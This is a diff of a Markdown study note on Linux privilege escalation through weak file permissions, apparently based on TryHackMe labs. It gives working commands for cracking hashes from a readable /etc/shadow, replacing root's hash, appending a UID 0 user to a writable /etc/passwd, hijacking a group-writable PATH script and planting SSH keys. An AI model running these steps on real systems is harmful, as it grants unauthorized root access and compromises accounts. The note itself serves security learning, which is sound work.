@@ -1,59 +1,91 @@
 ---
 title: "Weak File Permissions"
 created: 2026-03-11
+updated: 2026-12-24
 type: technique
 tags: [linux, privesc, technique]
 ---
 
-Lets talk about wild vulnerabilities that take place in security due to weak file permissions:
+`/etc/passwd` and `/etc/shadow` decide who can log in and with which password. Being able to read or write the wrong one is enough to become root.
+
+```bash
+ls -l /etc/passwd /etc/shadow
+```
+
+| File | Normal Mode | If Readable | If Writable |
+|------|-------------|-------------|-------------|
+| `/etc/passwd` | `-rw-r--r-- root root` | Expected | Add a UID 0 user |
+| `/etc/shadow` | `-rw-r----- root shadow` (Debian/Ubuntu) | Crack the hashes | Replace root's hash |
+
 # Readable /etc/shadow
 
-If the shadow file is readable by users, we can view the content using `cat /etc/shadow`, then we would just copy the hash of any user we want to crack its hash to a txt file and then use john the ripper to crack it using the following commands:
+Copy the hash field (the second one, between the first two colons) into a file and crack it offline:
 
 ```bash
-echo '$6$Tb/euwmK$OXA.dwMeOAcopwBl68boTG5zi65wIHsc84OWAIye5VITLLtVlaXvRDJXET..it8r.jbrlpfZeMdwD3B0fGxJI0' > hash.txt & john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+echo '$6$hV3nQz8s$1hh7DfNbtV3AcTyV.2NI/p9XA/LVg.b./KzLMIocw7Rejt11RCJtunWw3gLvHrcgEx8n0e9FCIOwHgqeyA8dB.' > hash.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+john --show hash.txt
 ```
+
+Keep the single quotes, otherwise the shell expands the `$` parts. The prefix gives the algorithm: `$1$` MD5-crypt, `$5$` SHA-256-crypt, `$6$` SHA-512-crypt, `$y$` yescrypt.
+
 # Writable /etc/shadow
 
-We could just generate a password hash and replace the password hash of any user with the one we generated.
+Save a copy of the file, generate a new hash, and put it in root's second field:
 
 ```bash
-mkpasswd -m sha-512 newpasswordhere
+cp /etc/shadow /tmp/shadow.bak
+mkpasswd -m sha-512 'Slate-Ferry-31'
+nano /etc/shadow
+su root
 ```
 
-and then we use `nano` or `vim` to edit the `/etc/shadow` file
 # Writable /etc/passwd
 
-After enumerating using [[Automated Enumeration Tools|LinPEAS/LinEnum]], we might find some misconfigured file configuration, like making a specific user a a member of root group noting that the `/etc/passwd` file is writable by users of the root group. This allow us to add a new entry to the `/etc/passwd` file by accessing that user which has high privileges (member of the root group) and making the new entry a root user.
+This often comes from a user added to a group that can write the file. Login programs still accept a hash in the second field of `/etc/passwd`, so you can add a second root user without touching `/etc/shadow`.
 
-Before we add our new user, we first need to create a compliant password hash to add! We do this by using the command: 
+![If the second field in /etc/passwd is x, the hash comes from /etc/shadow. If it holds a hash, that hash is used directly, so a new line with UID 0 is a second root account](../../Attachments/figures/passwd-second-field.svg)
+
+**1. Generate a hash:**
 
 ```bash
-openssl passwd -1 -salt <salt> <password>
+openssl passwd -6 -salt Qm7wZt 'Slate-Ferry-31'    # SHA-512-crypt, $6$
+openssl passwd -1 'Slate-Ferry-31'                 # MD5-crypt, $1$, for very old systems
 ```
 
-For example if we want to make "123" password with the salt "new", we can get the following hash `$1$new$p7ptkEKU1HnaHpRtzNizS1`
+**2. Append a user with UID 0 and GID 0:**
 
-Finally we must add the entry according to this syntax `test:x:0:0:root:/root:/bin/bash` if we want to add a root user, for our example the entry should look like this: `new:$1$new$p7ptkEKU1HnaHpRtzNizS1:0:0:root:/root:/bin/bash`.
+```bash
+echo 'ops:$6$Qm7wZt$V8MWrHX5aLr/LT.0jVQ.MH25lhenbN8sOcW4GIvB1ywb7OgKeUR9aM1cvjAYxdHzXsl2eTh.oCUwfP2rKoT0u/:0:0:root:/root:/bin/bash' >> /etc/passwd
+```
+
+**3. Switch to it:**
+
+```bash
+su ops
+```
+
+Use `>>`. A single `>` empties the file and breaks logins.
+
 # Extra: Understanding /etc/passwd
 
-The /etc/passwd file stores essential information, which  is required during login. In other words, it stores user account information. The /etc/passwd is a plain text file. It contains a list of the system’s accounts, giving for each account some useful information like user ID, group ID, home directory, shell, and more.
+One line per account, seven fields separated by colons:
 
-The /etc/passwd file should have general read permission as many command utilities use it to map user IDs to user names. However, write access to the /etc/passwd must only limit for the superuser/root account. When it doesn't, or a user has erroneously been added to a write-allowed group. We have a vulnerability that can allow the creation of a root user that we can access.
+```
+olga:x:1004:1004:Olga Lind:/home/olga:/bin/bash
+```
 
-Understanding /etc/passwd format
+| Field | Example | Meaning |
+|-------|---------|---------|
+| Username | `olga` | Login name |
+| Password | `x` | `x` means the hash is in `/etc/shadow`. A hash here is used directly |
+| UID | `1004` | User ID. 0 is root, whatever the name is |
+| GID | `1004` | Primary group ID |
+| Comment | `Olga Lind` | Full name or description (GECOS) |
+| Home | `/home/olga` | Directory the user starts in |
+| Shell | `/bin/bash` | Program run at login. It doesn't have to be a shell |
 
-The /etc/passwd file contains one entry per line for each user (user account) of the system. All fields are separated by a colon : symbol. Total of seven fields as follows. Generally, /etc/passwd file entry looks as follows:
-
-    test:x:0:0:root:/root:/bin/bash
-
-Username: It is used when user logs in. It should be between 1 and 32 characters in length.
-Password: An x character indicates that encrypted password is stored in /etc/shadow file. Please note that you need to use the passwd command to compute the hash of a password typed at the CLI or to store/update the hash of the password in /etc/shadow file, in this case, the password hash is stored as an "x".
-User ID (UID): Each user must be assigned a user ID (UID). UID 0 (zero) is reserved for root and UIDs 1-99 are reserved for other predefined accounts. Further UID 100-999 are reserved by system for administrative and system accounts/groups.
-Group ID (GID): The primary group ID (stored in /etc/group file)
-User ID Info: The comment field. It allow you to add extra information about the users such as user’s full name, phone number etc. This field use by finger command.
-Home directory: The absolute path to the directory the user will be in when they log in. If this directory does not exists then users directory becomes /
-Command/shell: The absolute path of a command or shell (/bin/bash). Typically, this is a shell. Please note that it does not have to be a shell.
+On Debian and Ubuntu, `/etc/login.defs` gives regular users UIDs from 1000 to 60000, and system accounts sit below 1000. The file has to be world-readable, because tools such as `ls` use it to turn UIDs into names. Only root should be able to write it.
 
 # Group Write vs Ownership
 
@@ -63,13 +95,13 @@ This matters for PATH hijacks: if a file in a privileged PATH directory is group
 
 ```bash
 # You're in target_group, file is group-writable but you don't own it
-echo '#!/bin/bash' > /opt/bin/script.sh    # works (group write)
-chmod +x /opt/bin/script.sh                # FAILS (not owner)
+echo '#!/bin/bash' > /opt/bin/sync-stock    # works (group write)
+chmod +x /opt/bin/sync-stock                # FAILS (not owner)
 
 # If you have write on the PARENT directory, delete and recreate
-rm /opt/bin/script.sh                      # works (dir write)
-echo '#!/bin/bash' > /opt/bin/script.sh    # new file, YOU own it
-chmod +x /opt/bin/script.sh                # works (you're the owner now)
+rm /opt/bin/sync-stock                      # works (dir write)
+echo '#!/bin/bash' > /opt/bin/sync-stock    # new file, YOU own it
+chmod +x /opt/bin/sync-stock                # works (you're the owner now)
 ```
 
 # SSH Key Planting
@@ -83,4 +115,24 @@ echo "ssh-rsa AAAA..." > $HOME/.ssh/authorized_keys
 chmod 600 $HOME/.ssh/authorized_keys
 ```
 
-**StrictModes trap:** OpenSSH refuses key auth if `.ssh/` is group or world writable, or if `authorized_keys` has wrong permissions. Always set `chmod 700` on the directory and `chmod 600` on the file. If the script runs under a permissive umask, files get created with loose permissions and SSH silently rejects the key — no error message, just "Permission denied."
+The last command overwrites existing keys. Use `>>` to keep the user's own access working.
+
+**StrictModes trap:** with `StrictModes yes` (the default), OpenSSH refuses key auth if the home directory, `.ssh/`, or `authorized_keys` can be written by others. Always set `chmod 700` on the directory and `chmod 600` on the file. If the script runs under a permissive umask, files get created with loose permissions and the client only sees "Permission denied". The reason is in the server's log:
+
+```
+Authentication refused: bad ownership or modes for file /home/user/.ssh/authorized_keys
+```
+
+In a test on Ubuntu 24.04 (OpenSSH 9.6), a world-writable key file was refused, while a group-writable one passed because the group was the user's own private group. Don't rely on that, set the strict modes.
+
+## Related Notes
+
+- [[Unshadowing]] — combining passwd and shadow for John
+- [[Password Hashing]] — hash formats
+- [[SSH Authentication]] — how key login works
+- [[Exploiting PATH Variable]]
+
+## References
+
+- [OpenBSD manual: sshd_config(5), StrictModes](https://man.openbsd.org/sshd_config.5)
+- Based on: TryHackMe, [*Linux PrivEsc*](https://tryhackme.com/room/linuxprivesc) and [*Common Linux Privesc*](https://tryhackme.com/room/commonlinuxprivesc)
